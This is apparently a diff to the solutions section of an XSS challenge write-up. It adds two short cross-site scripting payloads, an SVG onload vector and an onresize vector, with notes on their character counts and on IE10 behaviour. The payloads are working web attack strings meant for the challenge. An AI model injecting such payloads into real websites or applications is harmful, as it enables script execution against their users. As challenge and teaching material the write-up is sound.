@@ -18,8 +18,14 @@ function escape(input) {
 ### Solutions
 
 ```
-Not public yet. Once the challenge stopped. (I can also make the repo private if necessary)
+"><svg/onload=prompt(1)>
 ```
+SVG is always good for a short and crisp attack vector. This one works with **24 characters** and was found by an overwhelming amount of participants.
+
+```
+"onresize=prompt(1)>
+```
+Not too wellknown however is, that MSIE, once loaded in IE10 document mode, fires resize-events for almost anything in the markup tree. This allows for another shortening, down to **20 characters**.
 
 ### Background Info
 
